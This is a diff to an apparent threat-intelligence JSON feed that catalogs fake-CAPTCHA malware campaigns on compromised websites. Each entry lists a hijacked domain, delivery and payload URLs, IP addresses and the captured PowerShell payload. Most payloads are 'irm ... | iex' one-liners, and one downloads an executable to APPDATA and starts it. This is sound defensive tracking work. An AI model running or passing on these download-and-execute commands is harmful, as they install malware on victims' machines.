@@ -1,5 +1,121 @@
 [
   {
+    "UrlDomain": "aapios.org",
+    "DeliveryUrl": [
+      "recap-cha.xyz",
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://cloflare-codes.beer/52fc2a4064b2f034"
+    ],
+    "IP": [
+      "66.235.200.146"
+    ],
+    "Related": [],
+    "Payload": "irm 'cloflare-codes.beer/52fc2a4064b2f034'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://cloflare-codes.beer/52fc2a4064b2f034"
+    ],
+    "ReportId": "cmxen50zp062w0oml5yxt1uae",
+    "ScannedAt": "2026-12-08T11:53:39.067000+00:00"
+  },
+  {
+    "UrlDomain": "xplorationstudios.com",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://cloflare-codes.beer/7c4d0d65250f582b"
+    ],
+    "IP": [
+      "77.37.83.200"
+    ],
+    "Related": [
+      {
+        "Value": "https://cloflare-codes.beer/api.php?s=d337fe5678dbf1893653249a44964fe325f0428d2f4be1ae&amp;_v=29945512",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://cloflare-codes.beer/api.php?s=d337fe5678dbf1893653249a44964fe325f0428d2f4be1ae&_v=29945512",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'cloflare-codes.beer/7c4d0d65250f582b'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://cloflare-codes.beer/7c4d0d65250f582b"
+    ],
+    "ReportId": "cmxen4qfm062c0omlavh0oc7x",
+    "ScannedAt": "2026-12-08T11:53:25.520000+00:00"
+  },
+  {
+    "UrlDomain": "www.chalisathaimassage.de",
+    "DeliveryUrl": [
+      "woodland-furniture.com"
+    ],
+    "PayloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "IP": [
+      "77.111.240.128"
+    ],
+    "Related": [
+      {
+        "Value": "iture.com",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit",
+    "ResolvedDownloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "ReportId": "cmxen4fay061s0omlvhtmoqhg",
+    "ScannedAt": "2026-12-08T11:53:11.114000+00:00"
+  },
+  {
+    "UrlDomain": "onaexplora.com",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://cloflare-codes.beer/5024b3d8be0f2098"
+    ],
+    "IP": [
+      "146.88.238.195"
+    ],
+    "Related": [
+      {
+        "Value": "https://cloflare-codes.beer/api.php?s=7f6210a091c37ae9bfa1bfd2562d440d842370e171427c6b&amp;_v=29945512",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'cloflare-codes.beer/5024b3d8be0f2098'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://cloflare-codes.beer/5024b3d8be0f2098"
+    ],
+    "ReportId": "cmxen40hy06130omlmy5cqda7",
+    "ScannedAt": "2026-12-08T11:52:51.910000+00:00"
+  },
+  {
+    "UrlDomain": "auth.dev.adoptsequence.com",
+    "DeliveryUrl": [
+      "fastly.jsdelivr.net"
+    ],
+    "PayloadUrl": [
+      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa",
+      "https://fastly.jsdelivr.net/g"
+    ],
+    "IP": [
+      "40.160.52.111"
+    ],
+    "Related": [],
+    "Payload": "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX",
+    "ResolvedDownloadUrl": [
+      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa"
+    ],
+    "ReportId": "cmxen37xz06030omlgy2cl2ck",
+    "ScannedAt": "2026-12-08T11:52:14.857000+00:00"
+  },
+  {
     "UrlDomain": "mncconsulting.co.ke",
     "DeliveryUrl": [
       "worktogetherr.com"
